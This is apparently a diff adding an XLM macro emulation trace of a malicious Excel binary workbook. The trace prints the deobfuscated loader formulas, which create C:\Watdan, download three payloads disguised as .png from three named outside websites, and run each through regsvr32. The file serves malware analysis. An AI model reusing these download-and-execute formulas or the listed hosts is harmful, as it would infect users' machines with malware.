@@ -1,0 +1,26 @@
+DOC:document                                     , Load              , opened Excel binary workbook (.xlsb); container: OPC/OOXML ZIP package
+DOC:document                                     , Load              , XLM workbook loaded; entry point: LLELFLLEF!E1
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: LLELFLLEF!E1
+XLM:E5                                           , FullEvaluation    , FORMULA(e,Bt2!B17)
+XLM:E5                                           , FullEvaluation    , FORMULA(r,Bt1!I3)
+XLM:E5                                           , FullEvaluation    , FORMULA("=CALL(""Kernel32"",""CreateDirectoryA"",""JCJ"",""C:\Watdan"",0)",E14)
+WINRT                                            , CallDLL           , kernel32.CreateDirectoryA(lpPathName="C:\Watdan",lpSecurityAttributes=0x0) -> TRUE [FullEvaluation]
+XLM:E5                                           , FullEvaluation    , FORMULA("=CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""https://institutodecienciasac.com/6P8ZY30bP7RO/d.p""&""ng"",""C:\Watdan\dxv1.ocx"",0,0)",E16)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"https://institutodecienciasac.com/6P8ZY30bP7RO/d.png","C:\Watdan\dxv1.ocx",0,0) -> 0 [PartialEvaluation]
+XLM:E5                                           , FullEvaluation    , FORMULA("=EXEC(""regsvr32 C:\Watdan\dxv1.ocx"")",E18)
+XLM:E5                                           , FullEvaluation    , FORMULA("=CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""https://umakisushi.com/DLkAMNiKboD/d.pn""&""g"",""C:\Watdan\dxv2.ocx"",0,0)",E20)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"https://umakisushi.com/DLkAMNiKboD/d.png","C:\Watdan\dxv2.ocx",0,0) -> 0 [PartialEvaluation]
+XLM:E5                                           , FullEvaluation    , FORMULA("=EXEC(""regsvr32 C:\Watdan\dxv2.ocx"")",E22)
+XLM:E5                                           , FullEvaluation    , FORMULA("=CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""https://ceciliamakeup.com/XH3AXY4l8dZ/d.p""&""ng"",""C:\Watdan\dxv3.ocx"",0,0)",E24)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"https://ceciliamakeup.com/XH3AXY4l8dZ/d.png","C:\Watdan\dxv3.ocx",0,0) -> 0 [PartialEvaluation]
+XLM:E5                                           , FullEvaluation    , FORMULA("=EXEC(""regsvr32 C:\Watdan\dxv3.ocx"")",E26)
+XLM:E5                                           , FullEvaluation    , FORMULA("=RETURN()",E36)
+XLM:E5                                           , FullEvaluation    , true
+XLM:E14                                          , HostAction        , CALL("Kernel32","CreateDirectoryA","JCJ","C:\Watdan",0)
+XLM:E16                                          , HostAction        , CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"https://institutodecienciasac.com/6P8ZY30bP7RO/d.png","C:\Watdan\dxv1.ocx",0,0)
+XLM:E18                                          , HostAction        , EXEC("regsvr32 C:\Watdan\dxv1.ocx")
+XLM:E20                                          , HostAction        , CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"https://umakisushi.com/DLkAMNiKboD/d.png","C:\Watdan\dxv2.ocx",0,0)
+XLM:E22                                          , HostAction        , EXEC("regsvr32 C:\Watdan\dxv2.ocx")
+XLM:E24                                          , HostAction        , CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"https://ceciliamakeup.com/XH3AXY4l8dZ/d.png","C:\Watdan\dxv3.ocx",0,0)
+XLM:E26                                          , HostAction        , EXEC("regsvr32 C:\Watdan\dxv3.ocx")
+XLM:E36                                          , FullEvaluation    , RETURN()
